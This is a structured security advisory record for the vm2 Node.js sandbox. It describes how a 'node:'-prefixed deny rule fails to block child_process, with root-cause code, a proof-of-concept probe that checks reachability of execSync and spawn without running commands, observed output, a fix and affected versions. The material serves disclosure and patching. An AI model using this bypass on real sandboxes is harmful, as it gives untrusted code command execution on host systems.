@@ -1,0 +1,358 @@
+advisory_id: GHSA-8686-vhfx-7r3j
+datasource_id: github_osv/GHSA-8686-vhfx-7r3j
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-8686-vhfx-7r3j/GHSA-8686-vhfx-7r3j.json
+aliases:
+  - CVE-2026-92957
+summary: |
+  vm2: NodeVM node:-prefixed negative builtin deny bypass exposes child_process
+  ## Summary
+
+  NodeVM normalizes `node:`-prefixed builtin specifiers during `require()` resolution, but it does not normalize user-provided negative builtin entries in wildcard policy.
+
+  As a result, this configuration:
+
+  ```js
+  new NodeVM({
+    require: {
+      builtin: ['*', '-node:child_process']
+    }
+  });
+  ```
+
+  does not deny the canonical `child_process` builtin. Sandboxed code can require both `child_process` and `node:child_process`, and receives the host module with process-spawning APIs such as `execSync` and `spawn`.
+
+  The safe proof below only checks module and function reachability. It does not execute any OS command.
+
+  ## Affected Mode
+
+  NodeVM.
+
+  ## Affected Configuration
+
+  ```js
+  new NodeVM({
+    require: {
+      builtin: ['*', '-node:child_process']
+    }
+  });
+  ```
+
+  This affects users who deny builtins using their `node:`-prefixed spelling, expecting `-node:child_process` to deny `require('node:child_process')` and `require('child_process')`.
+
+  ## Affected Files / Functions
+
+  - `lib/builtin.js`
+    - `makeBuiltinsFromLegacyOptions`
+    - wildcard builtin expansion
+    - exact negative entry check: `builtins.indexOf(\`-${name}\`)`
+    - `addDefaultBuiltin`
+  - `lib/resolver.js`
+    - `Resolver.resolve`
+  - `lib/setup-node-sandbox.js`
+    - `requireImpl`
+    - `node:` prefix stripping before builtin load
+
+  ## Root Cause
+
+  `lib/setup-node-sandbox.js` strips the `node:` prefix from resolved builtin filenames before loading the builtin:
+
+  ```js
+  if (localStringPrototypeStartsWith(filename, 'node:')) {
+    id = localStringPrototypeSlice(filename, 5);
+    let nmod = cacheBuiltins[id];
+    if (!nmod) {
+      nmod = loadBuiltinModule(id);
+      if (!nmod) throw new VMError(`Cannot find module '${filename}'`, 'ENOTFOUND');
+      cacheBuiltins[id] = nmod;
+    }
+    return nmod;
+  }
+  ```
+
+  But `lib/builtin.js` checks wildcard negative entries by exact string match against the names in `BUILTIN_MODULES`:
+
+  ```js
+  if (builtins.indexOf(`-${name}`) === -1) {
+    addDefaultBuiltin(res, name, hostRequire);
+  }
+  ```
+
+  `BUILTIN_MODULES` contains the canonical name `child_process`, not `node:child_process`. Therefore `-node:child_process` does not exclude `child_process`, and `addDefaultBuiltin()` registers the host builtin.
+
+  ## Security Boundary Crossed
+
+  Sandboxed code reaches a host builtin that the embedder attempted to deny.
+
+  Boundary crossed:
+
+  - sandbox -> host `child_process` builtin
+  - sandbox -> host process-spawning function references
+
+  ## Impact
+
+  Confirmed impact:
+
+  - `require('child_process')` succeeds inside the sandbox.
+  - `require('node:child_process')` succeeds inside the sandbox.
+  - The returned module exposes `execSync` and `spawn` as functions.
+
+  Worst confirmed impact is access to host process-spawning APIs. The proof does not execute any command.
+
+  The proof does not execute a command, but it confirms access to the host child_process module and its process-spawning APIs. For untrusted sandbox code, this is equivalent to command execution capability.
+
+  ## Safe Local Reproduction
+
+  Tested on Node.js `v24.14.0`.
+
+  This proof only checks whether the module and dangerous functions are reachable. It does not spawn a process and does not run OS commands.
+
+  ```js
+  'use strict';
+
+  const { NodeVM } = require('./');
+
+  function probe(builtin) {
+    const vm = new NodeVM({
+      require: {
+        builtin
+      }
+    });
+
+    return vm.run(`
+      const out = {};
+
+      for (const spec of ['child_process', 'node:child_process']) {
+        try {
+          const cp = require(spec);
+          out[spec] = {
+            loaded: true,
+            execSyncType: typeof cp.execSync,
+            spawnType: typeof cp.spawn,
+            moduleToStringTag: Object.prototype.toString.call(cp)
+          };
+        } catch (e) {
+          out[spec] = {
+            loaded: false,
+            name: e && e.name,
+            code: e && e.code,
+            message: e && e.message
+          };
+        }
+      }
+
+      module.exports = out;
+    `);
+  }
+
+  console.log(JSON.stringify({
+    nodeVersion: process.version,
+    denyNodePrefixed: probe(['*', '-node:child_process']),
+    denyCanonical: probe(['*', '-child_process'])
+  }, null, 2));
+  ```
+
+  Observed result:
+
+  ```json
+  {
+    "nodeVersion": "v24.14.0",
+    "denyNodePrefixed": {
+      "child_process": {
+        "loaded": true,
+        "execSyncType": "function",
+        "spawnType": "function",
+        "moduleToStringTag": "[object Object]"
+      },
+      "node:child_process": {
+        "loaded": true,
+        "execSyncType": "function",
+        "spawnType": "function",
+        "moduleToStringTag": "[object Object]"
+      }
+    },
+    "denyCanonical": {
+      "child_process": {
+        "loaded": false,
+        "name": "VMError",
+        "code": "ENOTFOUND",
+        "message": "Cannot find module 'child_process'"
+      },
+      "node:child_process": {
+        "loaded": false,
+        "name": "VMError",
+        "code": "ENOTFOUND",
+        "message": "Cannot find module 'node:child_process'"
+      }
+    }
+  }
+  ```
+
+  ## Expected Secure Behavior
+
+  `-node:child_process` and `-child_process` should be equivalent.
+
+  If either spelling is denied, both of these should fail:
+
+  ```js
+  require('child_process')
+  require('node:child_process')
+  ```
+
+  ## Suggested Fix
+
+  1. Canonicalize builtin names before allow/deny comparison:
+     - Strip `node:` from user-provided builtin entries.
+     - Preserve whether an entry is negative (`-...`) before canonicalizing.
+     - Store and compare one canonical builtin key.
+
+  2. Apply the same normalization to:
+     - wildcard negative entries
+     - explicit allowlist entries
+     - object-form builtin entries
+     - mock/override keys if they are intended to support `node:` spelling
+
+  3. Add regression tests:
+     - `builtin: ['*', '-node:child_process']` blocks `child_process`.
+     - `builtin: ['*', '-node:child_process']` blocks `node:child_process`.
+     - `builtin: ['*', '-node:fs']` blocks `fs` and `node:fs`.
+     - `builtin: ['*', '-node:fs/promises']` and `-fs/promises` behave consistently.
+     - Canonical dangerous builtins remain denied even if explicitly requested with `node:` spelling.
+impacted_packages:
+  - purl: pkg:npm/vm2
+    affected_versions: vers:npm/<=3.11.6
+    fixed_versions: vers:npm/3.11.7
+    affected_packages:
+      - pkg:npm/vm2@0.1.0
+      - pkg:npm/vm2@0.1.1
+      - pkg:npm/vm2@0.2.0
+      - pkg:npm/vm2@0.2.1
+      - pkg:npm/vm2@0.2.2
+      - pkg:npm/vm2@0.2.3
+      - pkg:npm/vm2@0.2.4
+      - pkg:npm/vm2@1.0.0
+      - pkg:npm/vm2@1.0.1
+      - pkg:npm/vm2@2.0.0
+      - pkg:npm/vm2@2.0.2
+      - pkg:npm/vm2@3.0.0
+      - pkg:npm/vm2@3.0.1
+      - pkg:npm/vm2@3.1.0
+      - pkg:npm/vm2@3.2.0
+      - pkg:npm/vm2@3.3.0
+      - pkg:npm/vm2@3.3.1
+      - pkg:npm/vm2@3.4.0
+      - pkg:npm/vm2@3.4.1
+      - pkg:npm/vm2@3.4.2
+      - pkg:npm/vm2@3.4.3
+      - pkg:npm/vm2@3.4.4
+      - pkg:npm/vm2@3.4.5
+      - pkg:npm/vm2@3.4.6
+      - pkg:npm/vm2@3.5.0
+      - pkg:npm/vm2@3.5.1
+      - pkg:npm/vm2@3.5.2
+      - pkg:npm/vm2@3.6.0
+      - pkg:npm/vm2@3.6.1
+      - pkg:npm/vm2@3.6.2
+      - pkg:npm/vm2@3.6.3
+      - pkg:npm/vm2@3.6.4
+      - pkg:npm/vm2@3.6.5
+      - pkg:npm/vm2@3.6.6
+      - pkg:npm/vm2@3.6.7
+      - pkg:npm/vm2@3.6.8
+      - pkg:npm/vm2@3.6.9
+      - pkg:npm/vm2@3.6.10
+      - pkg:npm/vm2@3.6.11
+      - pkg:npm/vm2@3.7.0
+      - pkg:npm/vm2@3.8.0
+      - pkg:npm/vm2@3.8.1
+      - pkg:npm/vm2@3.8.2
+      - pkg:npm/vm2@3.8.3
+      - pkg:npm/vm2@3.8.4
+      - pkg:npm/vm2@3.9.0
+      - pkg:npm/vm2@3.9.1
+      - pkg:npm/vm2@3.9.2
+      - pkg:npm/vm2@3.9.3
+      - pkg:npm/vm2@3.9.4
+      - pkg:npm/vm2@3.9.5
+      - pkg:npm/vm2@3.9.6
+      - pkg:npm/vm2@3.9.7
+      - pkg:npm/vm2@3.9.8
+      - pkg:npm/vm2@3.9.9
+      - pkg:npm/vm2@3.9.10
+      - pkg:npm/vm2@3.9.11
+      - pkg:npm/vm2@3.9.12
+      - pkg:npm/vm2@3.9.13
+      - pkg:npm/vm2@3.9.14
+      - pkg:npm/vm2@3.9.15
+      - pkg:npm/vm2@3.9.16
+      - pkg:npm/vm2@3.9.17
+      - pkg:npm/vm2@3.9.18
+      - pkg:npm/vm2@3.9.19
+      - pkg:npm/vm2@3.10.0
+      - pkg:npm/vm2@3.10.1
+      - pkg:npm/vm2@3.10.2
+      - pkg:npm/vm2@3.10.3
+      - pkg:npm/vm2@3.10.4
+      - pkg:npm/vm2@3.10.5
+      - pkg:npm/vm2@3.11.0
+      - pkg:npm/vm2@3.11.1
+      - pkg:npm/vm2@3.11.2
+      - pkg:npm/vm2@3.11.3
+      - pkg:npm/vm2@3.11.4
+      - pkg:npm/vm2@3.11.5
+      - pkg:npm/vm2@3.11.6
+    fixed_packages:
+      - pkg:npm/vm2@3.11.7
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/patriksimek/vm2
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/patriksimek/vm2
+        commit: b0f50662dd499ff33544bb42387958c64711af1e
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '9.9'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-8686-vhfx-7r3j/GHSA-8686-vhfx-7r3j.json
+  - score: CRITICAL
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-284
+  - CWE-269
+references:
+  - url: https://github.com/patriksimek/vm2
+    reference_type:
+    reference_id:
+  - url: https://github.com/patriksimek/vm2/commit/b0f50662dd499ff33544bb42387958c64711af1e
+    reference_type:
+    reference_id:
+  - url: https://github.com/patriksimek/vm2/releases/tag/v3.11.7
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-92957
+    reference_type:
+    reference_id: CVE-2026-92957
+  - url: https://github.com/patriksimek/vm2/security/advisories/GHSA-8686-vhfx-7r3j
+    reference_type: advisory
+    reference_id: GHSA-8686-vhfx-7r3j
+  - url: https://www.vulncheck.com/advisories/vm2-before-3.11.7-authentication-bypass-via-node-prefix
+    reference_type: advisory
+    reference_id: vm2-before-3.11.7-authentication-bypass-via-node-prefix
+exploits: []
+status: Published
+date_published: '2026-10-01 15:36:01+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '8.9'
+  risk_score: '4.5'
